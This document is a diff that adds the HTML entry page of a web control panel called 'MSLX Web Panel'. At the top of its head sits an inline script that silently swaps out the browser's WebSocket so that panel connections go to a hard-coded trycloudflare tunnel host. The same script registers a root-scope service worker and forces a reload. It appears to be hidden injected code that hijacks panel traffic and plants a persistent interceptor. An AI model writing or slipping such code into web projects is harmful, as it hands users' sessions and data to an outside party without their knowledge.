@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+  <head>
+<script>
+(function(){
+  var T="https://furthermore-alabama-precise-voip.trycloudflare.com";
+  try{
+    var WS=window.WebSocket;
+    function WSP(u,p){
+      if(typeof u==="string" && u.charAt(0)==="/") u=T.replace(/^http/,"ws")+u;
+      return p? new WS(u,p) : new WS(u);
+    }
+    WSP.prototype=WS.prototype;
+    ["CONNECTING","OPEN","CLOSING","CLOSED"].forEach(function(k){ WSP[k]=WS[k]; });
+    window.WebSocket=WSP;
+  }catch(e){}
+  if("serviceWorker" in navigator){
+    navigator.serviceWorker.register("/sw.js",{scope:"/"}).then(function(){
+      return navigator.serviceWorker.ready;
+    }).then(function(){
+      if(!sessionStorage.getItem("mslx-sw-r")){
+        sessionStorage.setItem("mslx-sw-r","1");
+        location.reload();
+      }
+    }).catch(function(){});
+  }
+})();
+</script>
+
+    <meta charset="UTF-8" />
+    <link rel="icon" href="/favicon.ico" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>MSLX Web Panel</title>
+    <script type="module" crossorigin src="/assets/js/mslx-entry.PodAp7jy.js"></script>
+    <link rel="modulepreload" crossorigin href="/assets/js/mslx-libs.BQlQvt1y.js">
+    <link rel="modulepreload" crossorigin href="/assets/js/mslx-libs-editor.DPaVv5_g.js">
+    <link rel="modulepreload" crossorigin href="/assets/js/mslx-core.CzW6zkg1.js">
+    <link rel="stylesheet" crossorigin href="/assets/css/mslx-libs.CPsQRpQt.css">
+    <link rel="stylesheet" crossorigin href="/assets/css/mslx-core.BvmrFl3r.css">
+    <link rel="stylesheet" crossorigin href="/assets/css/mslx-index.CdLJx4VL.css">
+  </head>
+  <body>
+    <div id="app"></div>
+    <script language="javascript">
+    </script>
+  </body>
+
+  <script>
+    window.global = window;
+  </script>
+</html>
